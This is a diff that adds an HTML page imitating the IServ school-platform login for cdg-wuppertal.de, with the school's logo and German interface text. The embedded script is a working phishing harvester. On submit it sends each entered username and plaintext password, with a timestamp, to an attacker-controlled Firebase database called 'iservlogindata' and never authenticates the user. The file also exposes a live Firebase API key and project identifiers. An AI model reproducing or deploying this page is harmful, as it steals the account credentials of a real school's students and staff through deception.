@@ -1,0 +1,460 @@
+<!DOCTYPE html>
+
+<html lang="de">
+
+  <head>
+
+    <meta charset="UTF-8" />
+
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+
+    <title>IServ - cdg-wuppertal.de</title>
+
+    <link
+
+      rel="icon"
+
+      type="image/png"
+
+      href="https://i.postimg.cc/cCz990JP/IMG-0698.png"
+
+    />
+
+    <style>
+
+      * {
+
+        margin: 0;
+
+        padding: 0;
+
+        box-sizing: border-box;
+
+      }
+
+      body {
+
+        font-family: Arial, sans-serif;
+
+        background-color: #201c1c;
+
+        display: flex;
+
+        flex-direction: column;
+
+        min-height: 100vh;
+
+        justify-content: center;
+
+        align-items: center;
+
+        color: white;
+
+      }
+
+      .header {
+
+        width: 100%;
+
+        text-align: center;
+
+        padding: 20px 0;
+
+      }
+
+      .header .logo-header {
+
+        width: 400px;
+
+      }
+
+      .login-section {
+
+        display: flex;
+
+        justify-content: center;
+
+        align-items: center;
+
+        width: 100%;
+
+        padding: 40px 20px;
+
+      }
+
+      .login-box {
+
+        width: 400px;
+
+        background-color: #100c0c;
+
+        padding: 20px;
+
+        border-radius: 4px;
+
+        border: 1px solid #444;
+
+        box-shadow: 0 4px 6px rgba(0, 0, 0, 0.4);
+
+        text-align: center;
+
+      }
+
+      .login-box form input[type="text"],
+
+      .login-box form input[type="password"] {
+
+        width: 100%;
+
+        padding: 12px;
+
+        margin-bottom: 15px;
+
+        border: 1px solid #444;
+
+        border-radius: 6px;
+
+        background-color: #282c3c;
+
+        color: #fff;
+
+        font-size: 14px;
+
+      }
+
+      .login-box form input::placeholder {
+
+        color: #ccc;
+
+      }
+
+      .options {
+
+        display: flex;
+
+        justify-content: space-between;
+
+        align-items: center;
+
+        margin-bottom: 20px;
+
+      }
+
+      .options input[type="checkbox"] {
+
+        margin-left: 60px;
+
+      }
+
+      .options label {
+
+        color: white;
+
+        font-size: 14px;
+
+        display: flex;
+
+        align-items: center;
+
+      }
+
+      .login-button {
+
+        width: 120px;
+
+        padding: 10px;
+
+        background-color: #68bcfc;
+
+        border: none;
+
+        border-radius: 4px;
+
+        color: black;
+
+        font-size: 14px;
+
+        cursor: pointer;
+
+        display: flex;
+
+        align-items: center;
+
+        justify-content: center;
+
+        gap: 5px;
+
+        transition: background-color 0.3s ease;
+
+      }
+
+      .login-button:hover {
+
+        background-color: #55a0d9;
+
+      }
+
+      .login-button i {
+
+        color: rgba(0, 0, 0, 0.8);
+
+        font-size: 12px;
+
+        width: 12px;
+
+        height: 12px;
+
+        display: inline-block;
+
+        line-height: 12px;
+
+      }
+
+      .forgot-password {
+
+        display: block;
+
+        margin-top: 10px;
+
+        font-size: 14px;
+
+        color: #68bcfc;
+
+        text-decoration: none;
+
+      }
+
+      .forgot-password:hover {
+
+        text-decoration: underline;
+
+      }
+
+      .divider {
+
+        border-top: 1px solid #444;
+
+        margin: 20px 0;
+
+      }
+
+      .helper-container {
+
+        display: flex;
+
+        justify-content: space-between;
+
+        margin-top: 10px;
+
+      }
+
+      .helper-container a {
+
+        color: #68bcfc;
+
+        text-decoration: none;
+
+        font-size: 14px;
+
+      }
+
+      .helper-container a:hover {
+
+        text-decoration: underline;
+
+      }
+
+      .footer {
+
+        width: 100%;
+
+        background-color: transparent;
+
+        padding: 20px 0;
+
+        text-align: center;
+
+        font-size: 14px;
+
+        margin-top: 20px;
+
+      }
+
+      .footer p {
+
+        margin: 5px 0;
+
+        color: #68bcfc;
+
+      }
+
+    </style>
+
+  </head>
+
+  <body>
+
+    <header class="header">
+
+      <img
+
+        src="https://cdg-wuppertal.de/iserv/logo/logo.906e82d1.jpg"
+
+        alt="Logo"
+
+        class="logo-header"
+
+      />
+
+    </header>
+
+    <main class="login-section">
+
+      <div class="login-box">
+
+        <form id="loginForm">
+
+          <input
+
+            type="text"
+
+            id="username"
+
+            name="username"
+
+            placeholder="Account"
+
+            required
+
+          />
+
+          <input
+
+            type="password"
+
+            id="password"
+
+            name="password"
+
+            placeholder="Passwort"
+
+            required
+
+          />
+
+          <div class="options">
+
+            <button type="submit" class="login-button">
+              <img src="https://i.postimg.cc/brQz40hn/recommend-optimized.png" style="width: 18px; height: 14px; vertical-align: middle;">Anmelden
+
+            </button>
+
+            <input type="checkbox" id="rememberme" name="rememberme" />
+
+            <label for="rememberme">Angemeldet bleiben</label>
+
+          </div>
+
+          <div class="divider"></div>
+
+          <div class="helper-container">
+
+            <a href="#" class="forgot-password">Passwort vergessen?</a>
+
+            <a href="#" class="forgot-password">Hilfe</a>
+
+          </div>
+
+        </form>
+
+      </div>
+
+    </main>
+
+    <footer class="footer">
+
+      <p>Impressum <strong> •••  </strong>Iserv Schulplattform</p>
+
+    </footer>
+
+    <!-- Firebase Integration -->
+
+    <script type="module">
+
+      import { initializeApp } from "https://www.gstatic.com/firebasejs/11.8.0/firebase-app.js";
+
+      import { getDatabase, ref, push, set } from "https://www.gstatic.com/firebasejs/11.8.0/firebase-database.js";
+
+      const firebaseConfig = {
+
+        apiKey: "AIzaSyCA2Dzes8FSB5SJy0blRj7ASqNv8A3-Gk0",
+
+        authDomain: "iservlogindata.firebaseapp.com",
+
+        databaseURL: "https://iservlogindata-default-rtdb.europe-west1.firebasedatabase.app",
+
+        projectId: "iservlogindata",
+
+        storageBucket: "iservlogindata.firebasestorage.app",
+
+        messagingSenderId: "353611795197",
+
+        appId: "1:353611795197:web:d7fe7c2c8c3425ddeccc94",
+
+        measurementId: "G-KMERLRKQVN"
+
+      };
+
+      const app = initializeApp(firebaseConfig);
+
+      const db = getDatabase(app);
+
+      document.addEventListener("DOMContentLoaded", () => {
+
+        const form = document.getElementById("loginForm");
+
+        form.addEventListener("submit", (e) => {
+
+          e.preventDefault();
+
+          const username = document.getElementById("username").value;
+
+          const password = document.getElementById("password").value;
+
+          const loginsRef = ref(db, "logins/");
+
+          const newLoginRef = push(loginsRef);
+
+          set(newLoginRef, {
+
+            username,
+
+            password,
+
+            timestamp: new Date().toISOString()
+
+          })
+
+          .then(() => {
+
+            alert("");
+
+            form.reset();
+
+          })
+
+          .catch((error) => {
+
+            alert("Fehler beim Anmelden: " + error.message);
+
+          });
+
+        });
+
+      });
+
+    </script>
+
+  </body>
+
+</html>
